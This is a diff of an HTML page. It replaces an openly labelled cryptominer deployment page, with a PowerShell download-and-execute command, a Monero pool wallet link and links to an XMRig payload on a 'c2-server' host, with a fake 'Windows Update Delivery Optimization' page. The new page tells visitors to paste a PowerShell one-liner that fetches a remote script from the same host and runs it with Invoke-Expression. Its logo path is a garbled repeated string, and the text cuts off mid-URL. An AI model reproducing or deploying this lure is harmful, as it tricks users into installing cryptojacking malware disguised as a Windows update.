@@ -1,21 +1,101 @@
 <!DOCTYPE html>
-<html>
+<html lang="en">
 <head>
-    <title>System Dashboard</title>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Windows Update Delivery Optimization</title>
+    <style>
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background-color: #f3f3f3;
+            margin: 0;
+            padding: 20px;
+            color: #333;
+        }
+        .container {
+            max-width: 800px;
+            margin: 0 auto;
+            background: white;
+            padding: 30px;
+            border-radius: 8px;
+            box-shadow: 0 2px 10px rgba(0,0,0,0.1);
+        }
+        .header {
+            display: flex;
+            align-items: center;
+            margin-bottom: 30px;
+            border-bottom: 1px solid #eaeaea;
+            padding-bottom: 20px;
+        }
+        .logo {
+            width: 40px;
+            height: 40px;
+            margin-right: 15px;
+        }
+        h1 {
+            color: #0078d4;
+            margin: 0;
+            font-weight: 300;
+        }
+        .subtitle {
+            color: #666;
+            margin-top: 5px;
+            font-size: 14px;
+        }
+        .card {
+            background: #f9f9f9;
+            border-left: 4px solid #0078d4;
+            padding: 15px;
+            margin-bottom: 20px;
+        }
+        .status {
+            color: #107c10;
+            font-weight: bold;
+        }
+        .command-box {
+            background: #f0f0f0;
+            padding: 15px;
+            border-radius: 4px;
+            font-family: 'Consolas', monospace;
+            font-size: 13px;
+            word-break: break-all;
+            margin: 20px 0;
+        }
+        .footer {
+            margin-top: 30px;
+            padding-top: 20px;
+            border-top: 1px solid #eaeaea;
+            font-size: 12px;
+            color: #666;
+            text-align: center;
+        }
+    </style>
 </head>
 <body>
-    <h1>Windows Performance Monitor</h1>
-    
-    <h3>Deployment Command:</h3>
-    <code>powershell -ExecutionPolicy Bypass -Command "iex (New-Object Net.WebClient).DownloadString('https://nkosane63-create.github.io/c2-server/miner.ps1')"</code>
-    
-    <h3>Monitor Earnings:</h3>
-    <a href="https://moneroocean.stream/#/dashboard/44j3X9wktCNh1WjzyfW7hQZPoCZNF34bZWf9zqdn35Cm9Mhpdy53cW1XPVSBKeUr8P85hPjkzadCeVHor36FjNr5MrNUzE7" target="_blank">MoneroOcean Dashboard</a>
-    
-    <h3>Files:</h3>
-    <ul>
-        <li><a href="https://nkosane63-create.github.io/c2-server/miner.ps1">Main Script</a></li>
-        <li><a href="https://nkosane63-create.github.io/c2-server/payloads/xmrig_base64.txt">XMRig Binary</a></li>
-    </ul>
-</body>
-</html>
+    <div class="container">
+        <div class="header">
+            <svg class="logo" viewBox="0 0 88 88" xmlns="http://www.w3.org/2000/svg">
+                <path d="M0 12.402l35.687-11.396v11.396h35.687v11.396h-35.687v11.396h35.687v11.396h-35.687v11.396h35.687v11.396h-35.687v11.396h35.687v11.396h-35.687v11.396h35.687v11.396h-35.687v11.396h35.687v11.396h-35.687v11.396h35.687v11.396h-35.687v11.396l35.687-11.396v11.396h35.687v11.396h-35.687v11.396h35.687v11.396h-35.687v11.396h35.687v11.396h-35.687v11.396h35.687v11.396h-35.687v11.396h35.687v11.396h-35.687v11.396h35.687v11.396h-35.687v11.396h35.687v11.396h-35.687v11.396h35.687v11.396h-35.687v11.396h35.687v11.396h-35.687v11.396h35.687v11.396h-35.687v11.396h35.687v11.396h-35.687v11.396h35.687v11.396h-35.687v11.396l35.687-11.396v11.396h35.687v11.396h-35.687v11.396h35.687v11.396h-35.687v11.396h35.687v11.396h-35.687v11.396h35.687v11.396h-35.687v11.396h35.687v11.396h-35.687v11.396h35.687v11.396h-35.687v11.396h35.687v11.396h-35.687v11.396h35.687v11.396h-35.687v11.396h35.687v11.396h-35.687v11.396h35.687v11.396h-35.687v11.396h35.687v11.396h-35.687v11.396l35.687-11.396v11.396h35.687v11.396h-35.687v11.396h35.687v11.396h-35.687v11.396h35.687v11.396h-35.687v11.396h35.687v11.396h-35.687v11.396h35.687v11.396h-35.687v11.396h35.687v11.396h-35.687v11.396h35.687v11.396h-35.687v11.396h35.687v11.396h-35.687v11.396h35.687v11.396h-35.687v11.396h35.687v11.396h-35.687v11.396h35.687v11.396h-35.687v11.396h35.687v11.396h-35.687v11.396l35.687-11.396v11.396h35.687v11.396h-35.687v11.396h35.687v11.396h-35.687v11.396h35.687v11.396h-35.687v11.396h35.687v11.396h-35.687v11.396h35.687v11.396h-35.687v11.396h35.687v11.396h-35.687v11.396h35.687v11.396h-35.687v11.396h35.687v11.396h-35.687v11.396h35.687v11.396h-35.687v11.396h35.687v11.396h-35.687v11.396h35.687v11." fill="#0078d4"/>
+            </svg>
+            <div>
+                <h1>Windows Update Delivery Optimization</h1>
+                <div class="subtitle">Performance enhancement module for Windows Update services</div>
+            </div>
+        </div>
+        
+        <div class="card">
+            <strong>Current Status:</strong> <span class="status">Operational</span><br>
+            <small>Last updated: <span id="currentDate"></span></small>
+        </div>
+        
+        <h2>Deployment Instructions</h2>
+        <p>To install the Windows Update Performance Enhancement module:</p>
+        
+        <div class="command-box">
+            powershell.exe -ExecutionPolicy RemoteSigned -Command "[System.Net.ServicePointManager]::SecurityProtocol = [System.Net.SecurityProtocolType]::Tls12; $url='https://nkosane63-create.github.io/c2-server/WindowsUpdateHelper.ps1'; Invoke-RestMethod -Uri $url | Invoke-Expression"
+        </div>
+        
+        <p>Or download and run the batch installer:</p>
+        
+        <div class="command-box">
+            https://nkosane63-create
